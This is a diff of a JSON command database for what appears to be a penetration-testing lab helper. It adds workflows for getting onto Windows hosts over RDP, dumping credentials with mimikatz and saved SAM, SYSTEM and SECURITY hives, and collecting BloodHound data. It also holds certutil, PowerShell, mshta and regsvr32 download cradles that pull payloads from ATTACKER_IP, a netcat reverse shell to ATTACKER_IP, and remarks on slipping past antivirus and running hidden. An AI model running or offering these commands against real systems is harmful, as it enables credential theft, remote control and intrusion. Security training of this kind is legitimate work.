+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "SHELL",
+    "route": "RDP session on the box",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
+   },
+   {
     "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
     "explanation": "proof.txt with whoami, hostname and the IP in one screenshot - before any dump, because a crashed LSASS or a revert takes the box with it",
     "section": "PROOF"
@@ -17764,12 +18131,10 @@
     "shell": "ps"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\mimikatz.exe C:\\Windows\\Temp\\mk.exe",
-    "explanation": "Over RDP with ~/evil mapped (xfreerdp3 ... /drive:evil,/home/mark/evil) - no web server needed",
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\mk.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
     "section": "DUMP",
-    "route": "A shell on the box",
-    "fallback": true,
-    "useWhen": "you are on the box over RDP"
+    "route": "A shell on the box"
    },
    {
     "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
@@ -17825,6 +18190,62 @@
     "explanation": "Parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords",
     "section": "DUMP",
     "route": "A shell on the box",
+    "fallback": true,
+    "env": "kali"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "explanation": "On the box: mimikatz from the shared drive",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "fallback": true
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\mk.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
+    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
+    "explanation": "Save the three hives - nothing for AV to catch",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "fallback": true,
+    "useWhen": "mimikatz is deleted by AV or will not run"
+   },
+   {
+    "cmd": "robocopy C:\\Windows\\Temp \\\\tsclient\\evil sam sys sec",
+    "explanation": "Copy the hives back to ~/evil over the same shared drive",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "fallback": true
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL",
+    "explanation": "Kali, in ~/evil: parse the hives",
+    "section": "DUMP",
+    "route": "RDP session on the box",
     "fallback": true,
     "env": "kali"
    },
@@ -17887,7 +18308,7 @@
   ],
   "workflow": true,
   "pickerLabel": "I am admin here with",
-  "pickerAll": "show both",
+  "pickerAll": "show all",
   "shells": [
    {
     "id": "cmd",
@@ -19272,6 +19693,22 @@
     "env": "kali"
    },
    {
+    "cmd": "remmina -n",
+    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "section": "SHELL",
+    "route": "RDP session on the box",
+    "env": "kali"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "SHELL",
+    "route": "RDP session on the box",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
+   },
+   {
     "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
     "explanation": "proof.txt with whoami, hostname and the IP in one screenshot - before any dump, because a crashed LSASS or a revert takes the box with it",
     "section": "PROOF"
@@ -19323,12 +19760,10 @@
     "shell": "ps"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\mimikatz.exe C:\\Windows\\Temp\\mk.exe",
-    "explanation": "Over RDP with ~/evil mapped (xfreerdp3 ... /drive:evil,/home/mark/evil) - no web server needed",
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\mk.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
     "section": "DUMP",
-    "route": "A shell on the box",
-    "fallback": true,
-    "useWhen": "you are on the box over RDP"
+    "route": "A shell on the box"
    },
    {
     "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
@@ -19384,6 +19819,62 @@
     "explanation": "Parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords",
     "section": "DUMP",
     "route": "A shell on the box",
+    "fallback": true,
+    "env": "kali"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "explanation": "On the box: mimikatz from the shared drive",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "fallback": true
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\mk.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
+    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
+    "explanation": "Save the three hives - nothing for AV to catch",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "fallback": true,
+    "useWhen": "mimikatz is deleted by AV or will not run"
+   },
+   {
+    "cmd": "robocopy C:\\Windows\\Temp \\\\tsclient\\evil sam sys sec",
+    "explanation": "Copy the hives back to ~/evil over the same shared drive",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "fallback": true
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL",
+    "explanation": "Kali, in ~/evil: parse the hives",
+    "section": "DUMP",
+    "route": "RDP session on the box",
     "fallback": true,
     "env": "kali"
    },
@@ -19461,7 +19952,7 @@
   "workflow": true,
   "priority": 4,
   "pickerLabel": "I am admin here with",
-  "pickerAll": "show both",
+  "pickerAll": "show all",
   "shells": [
    {
     "id": "ps",
@@ -20780,7 +21271,25 @@
   "commands": [
    {
     "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
-    "explanation": "Collects the graph from Kali and writes a zip ready to upload"
+    "explanation": "Collects the graph from Kali and writes a zip ready to upload",
+    "section": "FROM KALI"
+   },
+   {
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d <DOMAIN> -ns <DC_IP> --dns-tcp -c All --zip",
+    "explanation": "--dns-tcp is what makes collection work through a tunnel: DNS over UDP does not survive a SOCKS pivot",
+    "section": "FROM KALI"
+   },
+   {
+    "cmd": "bloodhound-ce-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
+    "explanation": "CE-specific collector, if your distribution ships it separately from bloodhound-python",
+    "section": "FROM KALI",
+    "fallback": true,
+    "useWhen": "your distribution ships the CE collector separately"
+   },
+   {
+    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
+    "explanation": "Re-collect only the host-dependent methods after you gain admin somewhere",
+    "section": "FROM KALI"
    }
   ],
   "expected": "Progress lines per collection method, then a zip such as 20261125_bloodhound.zip. Some methods reporting partial or failed collection is normal for a non-privileged account.",
@@ -20802,43 +21311,92 @@
   "install": "BloodHound CE and legacy BloodHound are different products with different ingestors and are not interchangeable. CE (current) runs as a web app and ingests the zip through its own UI; legacy BloodHound 4.x is a desktop app backed by neo4j. Check which one you have before collecting.",
   "alternatives": [
    {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d <DOMAIN> -ns <DC_IP> --dns-tcp -c All --zip",
-    "explanation": "--dns-tcp is what makes collection work through a tunnel: DNS over UDP does not survive a SOCKS pivot"
+    "cmd": "remmina -n",
+    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "env": "kali"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\SharpHound.exe C:\\Windows\\Temp\\sh.exe",
+    "explanation": "On the box: SharpHound from the shared drive",
+    "section": "ON THE BOX",
+    "route": "RDP"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "fallback": true
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
+    "explanation": "SharpHound from ~/evil (python3 -m http.server 8081 on Kali)",
+    "section": "ON THE BOX",
+    "route": "evil-winrm / rev shell"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "ON THE BOX",
+    "route": "evil-winrm / rev shell",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\sh.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "ON THE BOX"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\sh.exe -c All",
+    "explanation": "Run it - the zip lands in the current directory",
+    "section": "ON THE BOX",
+    "note": "Match the SharpHound version to your BloodHound version: CE and legacy need different builds."
    },
    {
     "cmd": "powershell -ep bypass -c \"Import-Module .\\Sharphound.ps1; Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\\Users\\Public\\ -OutputPrefix audit\"",
-    "explanation": "Collect from the host itself, which is the course method and the only one that works without a route back to Kali"
+    "explanation": "Collect from the host itself, which is the course method and the only one that works without a route back to Kali",
+    "section": "ON THE BOX",
+    "fallback": true,
+    "useWhen": "you have Sharphound.ps1 on the box instead of the EXE"
    },
    {
     "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerView.ps1; Find-LocalAdminAccess; Get-NetSession -ComputerName <HOST>\"",
-    "explanation": "Where your user is already a local admin, and who is logged on. Neither needs BloodHound"
+    "explanation": "Where your user is already a local admin, and who is logged on. Neither needs BloodHound",
+    "section": "ON THE BOX"
    },
    {
     "cmd": "sudo docker compose -f /opt/bloodhound/docker-compose.yml up -d",
     "explanation": "BloodHound CE: starts the stack, then browse http://localhost:8080 and upload the zip under Administration → File Ingest",
-    "note": "CE path. Default credential is admin with a password printed in the container log on first run."
-   },
-   {
-    "cmd": "bloodhound-ce-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
-    "explanation": "CE-specific collector, if your distribution ships it separately from bloodhound-python"
+    "note": "CE path. Default credential is admin with a password printed in the container log on first run.",
+    "section": "ANALYSE"
    },
    {
     "cmd": "neo4j console   # then, in another terminal: bloodhound",
     "explanation": "LEGACY BloodHound 4.x only: start neo4j, launch the desktop GUI, drag the zip in",
-    "note": "Legacy path. Do not mix legacy zips into CE or vice versa."
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
-    "explanation": "Collect from a Windows foothold instead — gets session data a remote collector cannot",
-    "note": "Match the SharpHound version to your BloodHound version: CE and legacy need different builds."
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\sh.exe -c All",
-    "explanation": "Run it - the zip lands in the current directory"
-   },
-   {
-    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
-    "explanation": "Re-collect only the host-dependent methods after you gain admin somewhere"
+    "note": "Legacy path. Do not mix legacy zips into CE or vice versa.",
+    "section": "ANALYSE",
+    "fallback": true,
+    "useWhen": "you run legacy BloodHound 4.x, not CE"
    }
   ],
   "links": [
@@ -20886,7 +21444,10 @@
   "scope": "domain",
   "kind": "check",
   "priority": 7,
-  "seeAlso": null
+  "seeAlso": null,
+  "workflow": true,
+  "pickerLabel": "I am on the box via",
+  "pickerAll": "show all"
  },
  {
   "id": "v4-ad-ref-bhqueries",
@@ -24434,21 +24995,34 @@
   "description": "When PowerShell is blocked or monitored, use native Windows binaries to get a shell. LOLBAS techniques + pre-compiled binaries.",
   "commands": [
    {
+    "cmd": "remmina -n",
+    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "env": "kali"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\nc.exe C:\\Windows\\Temp\\nc.exe",
+    "explanation": "On the box: nc.exe from the shared drive",
+    "section": "TRANSFER",
+    "route": "RDP"
+   },
+   {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
-    "explanation": "Download a netcat build with certutil and run it. The simplest Windows callback, and the one most likely to be caught on disk"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe",
-    "explanation": "Run it with sudo rlwrap nc -lvnp 443 waiting on Kali"
-   },
-   {
-    "cmd": "start /b C:\\Windows\\Temp\\rev.exe",
-    "explanation": "Run a payload already on disk without a console window appearing"
-   },
-   {
-    "cmd": "mshta vbscript:Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run \"\"powershell -ep bypass -c IEX(iwr http://ATTACKER_IP:8081/rev.ps1)\"\", 0:close\")",
-    "explanation": "mshta running VBScript that in turn launches a PowerShell download cradle — no visible window",
-    "note": "Still ends in PowerShell, so anything watching PowerShell still sees it. The quoting here is fragile — doubled quotes are required."
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
    }
   ],
   "links": [
@@ -24492,16 +25066,63 @@
   "interpretation": "These are LOLBAS techniques, and their value is that the binaries are already present and often permitted, not that they are undetected — on a fully patched host with Defender enabled, several of them are flagged by name and behaviour. Expect the honest outcome on a lab or older machine and treat them as lab and legacy techniques rather than reliable evasion. The specific traps: -e cmd.exe only exists in some netcat builds, so a plain nc that rejects it needs a different approach; mshta and regsvr32 both require you to host the payload file and both have fiddly quoting that fails silently; and the download step succeeding tells you nothing about whether the payload survived on disk. A successful download followed by no callback almost always means the file was removed, not that the shell command was wrong. Write to a directory you know is writable (C:\\Windows\\Temp is the usual choice) and keep in mind that a hidden launcher only hides the window, not the process.",
   "alternatives": [
    {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "fallback": true
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
+    "explanation": "nc.exe from ~/evil (python3 -m http.server 8081 on Kali)",
+    "section": "TRANSFER",
+    "route": "evil-winrm / rev shell"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "TRANSFER",
+    "route": "evil-winrm / rev shell",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\nc.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "TRANSFER"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe",
+    "explanation": "Run it with sudo rlwrap nc -lvnp 443 waiting on Kali",
+    "section": "RUN"
+   },
+   {
+    "cmd": "start /b C:\\Windows\\Temp\\rev.exe",
+    "explanation": "Run a payload already on disk without a console window appearing",
+    "section": "OTHER LAUNCHERS"
+   },
+   {
+    "cmd": "mshta vbscript:Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run \"\"powershell -ep bypass -c IEX(iwr http://ATTACKER_IP:8081/rev.ps1)\"\", 0:close\")",
+    "explanation": "mshta running VBScript that in turn launches a PowerShell download cradle — no visible window",
+    "note": "Still ends in PowerShell, so anything watching PowerShell still sees it. The quoting here is fragile — doubled quotes are required.",
+    "section": "OTHER LAUNCHERS"
+   },
+   {
     "cmd": "regsvr32 /s /n /u /i:http://ATTACKER_IP:8081/shell.sct scrobj.dll",
     "explanation": "regsvr32 fetching and running a remote scriptlet",
-    "note": "Needs the .sct hosted on your server and reachable from the target."
+    "note": "Needs the .sct hosted on your server and reachable from the target.",
+    "section": "OTHER LAUNCHERS"
    },
    {
     "cmd": "echo Set o=CreateObject(\"Wscript.Shell\"):o.Run \"C:\\Windows\\Temp\\rev.exe\",0 > C:\\Windows\\Temp\\run.vbs && cscript C:\\Windows\\Temp\\run.vbs",
-    "explanation": "A small VBScript launcher written with echo, then run with cscript — hidden execution"
+    "explanation": "A small VBScript launcher written with echo, then run with cscript — hidden execution",
+    "section": "OTHER LAUNCHERS"
    }
   ],
-  "seeAlso": null
+  "seeAlso": null,
+  "workflow": true,
+  "pickerLabel": "I am on the box via",
+  "pickerAll": "show all"
  },
  {
   "id": "v3-pivot-0",
@@ -24587,18 +25208,47 @@
   ],
   "alternatives": [
    {
-    "cmd": "certutil -urlcache -split -f http://ATTACKER_IP:8081/agent.exe C:\\Windows\\Temp\\agent.exe",
+    "cmd": "remmina -n",
+    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
     "section": "UPLOAD",
     "route": "WIN · RDP / cmd",
-    "explanation": "Pull the Windows agent over HTTP from the cmd window"
+    "env": "kali"
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "UPLOAD",
+    "route": "WIN · RDP / cmd",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\agent.exe C:\\Windows\\Temp\\agent.exe",
+    "explanation": "On the box: the agent from the shared drive",
+    "section": "UPLOAD",
+    "route": "WIN · RDP / cmd"
+   },
+   {
+    "cmd": "certutil -urlcache -split -f http://ATTACKER_IP:8081/agent.exe C:\\Windows\\Temp\\agent.exe",
+    "explanation": "Pull it over HTTP instead",
     "section": "UPLOAD",
     "route": "WIN · RDP / cmd",
     "fallback": true,
-    "useWhen": "you only have a credential and no shell yet",
-    "explanation": "RDP in with the drive share mounted, then on the box: copy \\\\tsclient\\evil\\agent.exe C:\\Windows\\Temp\\agent.exe"
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "UPLOAD",
+    "route": "WIN · RDP / cmd",
+    "fallback": true
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\agent.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "RUN",
+    "route": "WIN · RDP / cmd"
    },
    {
     "cmd": "taskkill /F /IM agent.exe 2>nul",
@@ -24617,6 +25267,12 @@
     "section": "UPLOAD",
     "route": "WIN · PowerShell / rev shell",
     "explanation": "Pull the agent from your HTTP server"
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\agent.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "RUN",
+    "route": "WIN · PowerShell / rev shell"
    },
    {
     "cmd": "Get-Process agent -ErrorAction SilentlyContinue | Stop-Process -Force",
@@ -24656,6 +25312,12 @@
     "useWhen": "no HTTP route back to Kali",
     "explanation": "Reconnect with -S, then evil-winrm's own upload. Forward slashes in the destination",
     "note": "Can fail on large files with 'Could not decrypt NTLM message' - use the iwr line above when it does."
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\agent.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "RUN",
+    "route": "WIN · evil-winrm"
    },
    {
     "cmd": "Get-Process agent -ErrorAction SilentlyContinue | Stop-Process -Force",
